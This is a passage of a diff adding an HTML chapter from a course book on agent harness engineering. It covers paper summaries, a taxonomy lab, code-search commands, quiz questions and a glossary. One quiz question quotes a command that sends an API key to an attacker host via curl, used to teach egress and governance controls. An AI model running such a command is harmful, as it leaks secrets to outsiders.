+      <p>This is a genuinely useful companion to the chapter, even though it is not the survey the curriculum meant. It asks what the "scaling axis" of a harness is. Pretraining has a clean one (compute), but in an agent, two trajectories with the same token count can differ completely in whether their feedback was any use. The authors define <strong>Effective Feedback Compute (EFC)</strong>, which credits a feedback event only if it is informative, valid, non-redundant, and retained, and <strong>harness efficiency</strong> η = EFC / raw compute.</p>
+      <p>The results bear directly on this chapter's thesis. In a matched-budget experiment, improving only the <em>quality</em> of feedback raised success from 0.27 to 0.90 without changing raw cost or tool calls. On real traces, a non-redundant, stable variant of EFC normalized by task demand explained R² = 0.93 of the variance, where raw compute had near-zero or negative fit. A companion control layer using EFC raised mean pass rate from 61.2% to 68.2% while cutting mean raw cost from 213.8 to 85.1 units. The authors also find that η depends on the task slice, so <em>harness quality is a harness × task interaction</em>, not a fixed property. The message for engineers: <strong>a better harness is not one that spends more; it is one that turns spending into feedback the model can use.</strong> Better error messages (Chapter 1.5) and better verification (Chapter 3.5) are EFC improvements.</p>
+    </div>
+  </article>
+
+  <article class="paper" id="p-hb">
+    <div class="ph">
+      <div class="kind">Benchmark · cited for the economic argument <span class="verified">verified on arXiv</span></div>
+      <h3>Harness-Bench: Measuring Harness Effects across Models in Realistic Agent Workflows</h3>
+      <div class="by">Yilun Yao et al. · May 2026 · <a href="https://arxiv.org/abs/2605.27922">arXiv:2605.27922</a> · full treatment in Chapter 3.6 and 4.7</div>
+    </div>
+    <div class="pb">
+      <p>A short preview, because the curriculum leans on it here. Harness-Bench fixes the task environment, budget, timeout, and evaluator, and varies the harness: six configurable harnesses × eight model backends × 106 sandboxed offline tasks, for 5,194 trajectories in total. Its score multiplies a binary security gate, task completion, and a process score (robustness, tool use, consistency). The best and worst harnesses differ by 23.8 points on the aggregate. The highest-scoring configurable harness also used <em>fewer</em> tokens than several weaker ones, so longer trajectories do not by themselves determine performance. Stronger models were less sensitive to the harness. Among failed runs, the most common symptoms were <strong>output-contract violations</strong> (36.4%) and <strong>tool errors without effective recovery</strong> (24.6%), both harness-addressable. Note that the harnesses tested are mostly personal-assistant runtimes in the OpenClaw family, not coding CLIs like Claude Code.</p>
+    </div>
+  </article>
+</section>
+
+<!-- ============================================================ -->
+<section id="lab" class="measure">
+  <h2><span class="hn">11</span>Lab 0.1 — the harness taxonomy sheet <span class="lvl l2">Working knowledge</span></h2>
+  <p>You will produce an <strong>8 × 7 matrix</strong>: eight systems by seven dimensions, where every cell holds a one-line evidence note and a source link. This sheet becomes the reference card you argue against for the rest of the course. Its value comes from the <em>evidence discipline</em>, not the ratings.</p>
+  <ol class="steps">
+    <li><b>Pick your eight systems.</b>Start from the table in Section 07. Swap in systems you actually use, but keep at least two open-source ones (you will read their code), one hosted product, and one research system.</li>
+    <li><b>Set up the sheet.</b>Use a spreadsheet or a Markdown table with columns <code>system, dimension, rating (Full/Partial/Absent/Unknown), evidence (one line), source (URL or file:line), date checked</code>. Use one row per cell, not a wide grid. That makes it filterable, and the date column matters because products change monthly.</li>
+    <li><b>Gather evidence in this order.</b>(1) Source code, if open: it is ground truth. (2) Official documentation. (3) The vendor's engineering blog. (4) Third-party analyses. Never rate from marketing pages alone. If the only evidence is a claim, rate it <em>Unknown</em> and say why.</li>
+    <li><b>Write evidence, not adjectives.</b>Bad: "good sandboxing." Good: "Bash runs under Seatbelt with writes restricted to cwd; network via allowlisted proxy (docs: sandboxing page, checked 2026-10-12)."</li>
+    <li><b>Fill the omission column.</b>For each system, write two sentences: what it deliberately leaves out, and under what threat and latency assumptions that omission is defensible.</li>
+    <li><b>Add a disclosure card for one system.</b>Using Zhang et al.'s Harness Card layers (Execution, Tool, Context, Scheduling, Observability, Verification, Governance), write a full card for one system you will be using during the course.</li>
+  </ol>
+  <div class="file"><span class="path">taxonomy.csv — two example rows</span><span class="tag">format</span></div>
+<pre><code>system,dimension,rating,evidence,source,checked
+SWE-agent,T,Full,"Custom ACI: windowed viewer (~100 lines), capped search, edit rejected if linter fails",arXiv:2405.15793 §2.2,2026-10-12
+Aider,E,Absent,"Commands run on the host after user confirmation; git commit per edit is the undo path",aider docs: /docs/usage,2026-10-12</code></pre>
+  <div class="note">
+    <span class="h">Grading rubric (self-assessment)</span>
+    <ul>
+      <li><strong>Pass:</strong> 56 cells filled; every non-Unknown cell has a source; omissions written for all eight.</li>
+      <li><strong>Strong:</strong> at least two cells where you <em>disagree</em> with a published classification (for example, the Meng et al. matrix) and explain why with evidence.</li>
+      <li><strong>Excellent:</strong> you found a claim in documentation that the source code contradicts.</li>
+    </ul>
+  </div>
+</section>
+
+<!-- ============================================================ -->
+<section id="gate" class="measure">
+  <h2><span class="hn">12</span>Mastery gate <span class="lvl l3">Production depth</span></h2>
+  <div class="gate">
+    <span class="h">Gate 0.1 — the twenty-minute dissection</span>
+    <p>Given an unfamiliar agent system's source tree, locate its <strong>loop</strong>, its <strong>tool registry</strong>, its <strong>context assembler</strong>, and its <strong>stop condition</strong> within 20 minutes. Then write one paragraph on what it will do badly, and why.</p>
+  </div>
+  <h3>A method that works on almost any codebase</h3>
+  <p>Agent codebases differ in style but share a skeleton, because they all speak to the same model APIs. Search for the API's vocabulary, not the authors' names for things.</p>
+<pre class="solo"><code><span class="t-c"># 1. The loop: find where the model is called, then walk outward to the enclosing loop</span>
+rg -n "messages\.create|chat\.completions|responses\.create|generate\(|\.stream\(" --type py
+rg -n "while True|for .* in range\(.*(max_)?(turns|steps|iterations)" --type py
+
+<span class="t-c"># 2. The tool registry: schemas are JSON objects with these keys</span>
+rg -n "input_schema|\"parameters\"|tool_choice|@tool|register_tool|function_call" --type py
+
+<span class="t-c"># 3. The context assembler: whoever builds `messages` or the system prompt</span>
+rg -n "system_prompt|SYSTEM_PROMPT|def (build|assemble|render).*(prompt|context|messages)" --type py
+
+<span class="t-c"># 4. Stop conditions: provider stop reasons and budget checks</span>
+rg -n "stop_reason|finish_reason|end_turn|max_(turns|steps|cost|tokens)|submit|is_done" --type py</code></pre>
+  <p>Practice on <code>mini-swe-agent</code> first: its whole agent class fits on a screen, so you can check your answers. Then try OpenHands, where the loop is an <em>agent controller</em> reacting to an <em>event stream</em> rather than a visible <code>while</code>. That is a good lesson that "the loop" can be event-driven.</p>
+  <h3>What a good "what will it do badly" paragraph looks like</h3>
+  <p>Tie each prediction to a specific code fact and a specific dimension. For example: "Tool output is truncated to the last 10,000 characters with no marker (<code>agent.py:88</code>), so on long test logs the model will miss the first failure and fix the wrong thing (T). The only stop conditions are the provider's end-of-turn signal and a 30-step cap (<code>agent.py:41</code>), so on tasks with flaky tests it will declare success early (L, V). There is no trace beyond stdout, so neither failure will be diagnosable after the fact (O)."</p>
+</section>
+
+<!-- ============================================================ -->
+<section id="quiz" class="measure">
+  <h2><span class="hn">13</span>Check yourself <span class="lvl l2">Working knowledge</span></h2>
+  <details class="q"><summary>A colleague says "we use LangGraph, so we have a harness." What is wrong with that sentence?</summary><div class="a"><p>LangGraph is a framework: a library of graph primitives. A harness is a running system with a loop that executes, a policy that gates, state that persists, and traces that are written. LangGraph can be <em>used to build</em> a harness, but by itself it has no opinion on permissions, context compaction, verification, or audit. The question to ask back is: "Where is your stop condition, your permission policy, and your trace?"</p></div></details>
+  <details class="q"><summary>Leaderboard row A is Model-1 in Harness-X at 62%; row B is Model-2 in Harness-Y at 58%. What can you conclude about Model-1 vs. Model-2?</summary><div class="a"><p>Almost nothing. The 4-point difference mixes the model effect, the harness effect, and their interaction. Zhang et al.'s controlled grid shows harness changes moving one model by 8.5–13 points, and ranking reversals in 6 of 9 comparisons. To compare models you need either the same harness for both (locked protocol) or a grid that varies both factors (factorial protocol).</p></div></details>
+  <details class="q"><summary>Name the completeness dimension most likely at fault for each: (a) the agent forgets the task after compaction; (b) it runs <code>curl attacker.com?k=$API_KEY</code>; (c) you cannot tell why last Tuesday's run failed; (d) it says "all tests pass" when they don't.</summary><div class="a"><p>(a) Context (C): the compaction dropped the task statement. (b) Governance (G) and Execution (E): no policy gate blocked an outbound request carrying a secret, and the sandbox allowed network egress. (c) Observability (O): no replayable trace. (d) Verification (V): completion was self-reported, not checked.</p></div></details>
+  <details class="q"><summary>Why does the controller view call the LLM "open-loop"?</summary><div class="a"><p>On its own, the model has no access to the true state, no memory across steps, and no feedback path. It sees only c(sₜ), the context the harness built. Error recovery, memory, and course correction exist only if the harness constructs the feedback path, so they are properties of the controller, not the policy.</p></div></details>
+  <details class="q"><summary>Give one harness component that a much stronger future model would make unnecessary, and one it would not. Justify both.</summary><div class="a"><p><em>Likely unnecessary:</em> elaborate step-by-step workflow prompts, or a retrieval pipeline compensating for weak long-context use. These are compensating structure. <em>Still necessary:</em> the sandbox and egress policy, because a smarter model is not a more trustworthy one under prompt injection; verification, because confident and wrong is still wrong; and traces, because you still need to debug and audit. Those are governing structure.</p></div></details>
+  <details class="q"><summary>In the LTS view, why is a bare ReAct loop not a harness?</summary><div class="a"><p>Its state machine collapses to {active, done}, and its transition function is undefined for error events: when a tool raises, there is no defined transition, so the system crashes or loops. That violates the safety property that termination must always be reachable. A harness must define a transition for every (state, event) pair, including errors.</p></div></details>
+  <details class="q"><summary>The curriculum says harness tuning gives "5–15 points on a fixed model." Which sources actually support a number in that range?</summary><div class="a"><p>AHE (+7.3 points on Terminal-Bench 2 with a fixed base model), Zhang et al.'s controlled grid (+8.5 to +13.0 points per model from H1 to H3), and Epoch AI's monitoring (up to 11 and 15 points of scaffold-only variation), as cited by Zhang et al. Harness-Bench's 23.8-point gap is in a composite diagnostic score averaged over models, so it is not a pass-rate delta on a fixed model.</p></div></details>
+</section>
+
+<!-- ============================================================ -->
+<section id="glossary" class="measure">
+  <h2><span class="hn">14</span>Glossary <span class="lvl l1">Foundations</span></h2>
+  <dl class="gloss">
+    <dt>Harness</dt><dd>Everything in an agent system that is not the model weights: the runtime that mediates between a stochastic policy and an environment with side effects.</dd>
+    <dt>Agent</dt><dd>The deployed pair (model, harness).</dd>
+    <dt>Framework</dt><dd>A library for building agentic systems (LangChain, LangGraph, and similar). Not a running system.</dd>
+    <dt>Policy (πθ)</dt><dd>The model viewed as a function from context to a distribution over actions.</dd>
+    <dt>Side effect</dt><dd>A change to the world caused by an action: a file written, a message sent, money spent.</dd>
+    <dt>ACI</dt><dd>Agent-computer interface: the tools and formats through which a model acts, designed for models the way a UI is designed for humans.</dd>
+    <dt>ETCLOVG</dt><dd>Execution, Tools, Context, Lifecycle, Observability, Verification, Governance: this course's seven completeness dimensions.</dd>
+    <dt>ETCSLV</dt><dd>Meng et al.'s six-component definition: Execution loop, Tool registry, Context manager, State store, Lifecycle hooks, Evaluation interface.</dd>
+    <dt>Harness Card</dt><dd>A structured disclosure of a harness configuration that accompanies a benchmark result (Zhang et al.).</dd>
+    <dt>HV / MV</dt><dd>Harness-induced and model-induced variance in a benchmark score across a model × harness grid.</dd>
+    <dt>Control lag</dt><dd>Steps between detecting an anomaly and a corrective signal reaching the model.</dd>
+    <dt>Compensating vs. governing structure</dt><dd>Our terms for harness parts that make up for model weakness (likely to be deleted as models improve) vs. parts that bound and observe behavior (permanent).</dd>
+  </dl>
+</section>
+
+<!-- ============================================================ -->
+<section id="sources" class="measure">
+  <h2><span class="hn">15</span>Source notes <span class="lvl l3">Production depth</span></h2>
+  <p>Every arXiv reference in this chapter was checked against arXiv metadata on 2026-10-15, and the papers were read from their full text. Corrections to the curriculum:</p>
+  <ul>
+    <li><strong>Survey link.</strong> The curriculum's arXiv link for <em>Agent Harness for LLM Agents: A Survey</em> (2605.29682) points to a different paper (<em>Scaling Laws for Agent Harnesses via Effective Feedback Compute</em>). The survey is on Preprints.org (10.20944/preprints202604.0428).</li>
+    <li><strong>Seven dimensions.</strong> The curriculum's seven dimensions are the ETCLOVG layers of a <em>different</em> survey: <em>Agent Harness Engineering: A Survey</em> (Li, Xiao, Zhang, Liu et al.; <a href="https://picrew.github.io/LLM-Harness/">project page</a>), not Meng et al., whose framework has six components (ETCSLV). Chapter 0.2 covers the ETCLOVG survey in depth.</li>
+    <li><strong>"5–15 points."</strong> Supported by AHE, the Zhang et al. grid, and Epoch AI's monitoring. Harness-Bench reports a composite-score gap rather than a fixed-model pass-rate delta.</li>
+    <li><strong>"Mid-tier models gain most."</strong> Harness-Bench supports the related claim that weaker backends are <em>more sensitive</em> to the harness. Treat "gain most" as a well-motivated hypothesis rather than an established result.</li>
+  </ul>
+  <p><strong>Additional sources consulted:</strong> OpenAI, <a href="https://openai.com/index/harness-engineering/">Harness engineering: leveraging Codex in an agent-first world</a> (Feb 2026); Han Lee, <a href="https://leehanchung.github.io/blogs/2026/05/08/hidden-technical-debt-agent-harness/">Hidden Technical Debt of AI Systems: Agent Harness</a> (May 2026); Palo Alto Networks Unit 42, <a href="https://unit42.paloaltonetworks.com/openclaw-ai-supply-chain-risk/">OpenClaw AI supply-chain risk</a>; the <a href="https://github.com/SWE-agent/mini-swe-agent">mini-swe-agent</a> repository; Wang et al., <a href="https://arxiv.org/abs/2607.12227">Rethinking the Evaluation of Harness Evolution</a> (2026).</p>
+</section>
+
+<nav class="pager" aria-label="Chapter navigation">
+  <a href="index.html"><span>← Previous</span>Book contents</a>
+  <a class="next" href="0-2-anatomy-of-a-harness.html"><span>Next →</span>0.2 Anatomy of a Claude Code-type system</a>
+</nav>
+<footer class="book"><p>Agent Harness Engineering — a book built from the course curriculum. Chapter 0.1 · Part 0 · Orientation.</p></footer>
+</main>
+</div>
+</body>
+</html>
